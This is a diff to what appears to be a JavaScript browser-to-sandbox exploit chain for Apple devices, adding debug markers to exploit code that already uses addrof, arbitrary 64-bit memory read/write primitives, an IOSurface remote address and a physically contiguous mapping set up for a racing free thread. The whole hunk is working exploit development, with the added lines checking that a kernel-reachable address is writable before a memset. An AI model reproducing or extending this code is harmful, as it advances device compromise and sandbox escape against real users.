@@ -1,4 +1,7 @@
 (() => {
+  // EARLY DIAG: write marker to func_offsets_buffer (readable by sbx1_main via mpd_read64)
+  // BEFORE fcall_init, to detect if pe_main even starts executing
+  try { write64(uread64(addrof(func_offsets_array) + 0x10n) + 0x3F00n, 0x50454541424C4500n); } catch(_e0) {} // "PEABLE\0"
   try {
     fcall_init();
   } catch(e) {
@@ -15,6 +18,8 @@
   }
   // Read IOSurface remote address from func_offsets entry 14 for marker writes
   let _marker_surface = uread64(func_offsets_buffer + 14n * 0x8n);
+  // DIAG: verify _marker_surface is valid (should be surface_address_remote)
+  write64(uread64(addrof(func_offsets_array) + 0x10n) + 0x3F08n, _marker_surface); // store raw value for sbx1 to read
   // DIAG: mark that we passed fcall_init
   write64(_marker_surface + 0x3F00n, 0x4643414c4c494e49n); // "INITFCAL"
   let PAGE_SIZE = 0x4000n;
@@ -726,13 +731,25 @@
     create_physically_contiguous_mapping(get_bigint_addr(pc_object), get_bigint_addr(pc_address), pc_size);
     LOG("[+] pc_object: " + pc_object.hex());
     LOG("[+] pc_address: " + pc_address.hex());
+    uwrite64(_marker_surface + 0x3F08n, 0x4950573031000000n); // "IPW01\0\0\0" — before memset
+    // Verify pc_address is writable before memset
+    let test_val = uread64(pc_address);
+    uwrite64(pc_address, 0xDEADBEEFCAFEBABEn);
+    let readback = uread64(pc_address);
+    if (readback != 0xDEADBEEFCAFEBABEn) {
+      LOG("[-] pc_address NOT writable! readback=" + readback.hex());
+      exit(0n);
+    }
+    LOG("[+] pc_address writable, test OK");
     memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
+    uwrite64(_marker_surface + 0x3F08n, 0x4950573032000000n); // "IPW02\0\0\0" — after memset
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
     uwrite64(free_target_size_sync_ptr, free_target_size);
     uwrite64(free_thread_start_ptr, 1n);
     uwrite64(go_sync_ptr, 1n);
+    uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — after free thread signaled
   }
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
